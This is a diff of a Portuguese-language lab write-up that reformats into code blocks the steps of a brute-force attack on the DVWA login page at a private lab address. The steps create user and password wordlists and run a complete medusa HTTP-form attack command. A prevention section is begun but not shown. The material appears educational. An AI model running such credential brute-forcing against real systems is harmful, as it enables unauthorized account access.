@@ -23,11 +23,19 @@ usei para sincronizar com a maquina que iria atacar.
 ```bash
 ping -c 3 192.168.10.2
 ```
-## **Processo de FORÇA BRUTA **
-primeiro defini quais seriam as metricas que ele usaria de usuario **echo -e "user\nmsfadmin\nadmin\nroot" > users.txt**.
-depois defini a metrica para  a senha **echo -e "123456\nmsfadmin\nadmin\nroot" > pass.txt**.
-depois disso fiz o ataque com a medusa com o comando **medusa -h 192.168.10.2 -U users.txt -P pass.txt -M http -m PAGE: 
-'/dvwa/login.php'/FORM:'username=^USER^&password=^PASS^&Login=login'/-m:'FAIL=Login failed' -t 6**.
+## Processo de FORÇA BRUTA 
+Primeiro defini quais seriam as metricas que ele usaria de usuario 
+```bash
+echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
+```
+depois defini a metrica para  a senha
+```bash
+echo -e "123456\nmsfadmin\nadmin\nroot" > pass.txt
+```
+depois disso fiz o ataque com a medusa com o comando 
+```bash
+medusa -h 192.168.10.2 -U users.txt -P pass.txt -M http -m PAGE: '/dvwa/login.php'/FORM:'username=^USER^&password=^PASS^&Login=login'/-m:'FAIL=Login failed' -t 6
+```
 depois testo a senha especialmente a primeira que der certo e entro no servidor.
 
 ## MEDIDA DE PREVENÇÃO
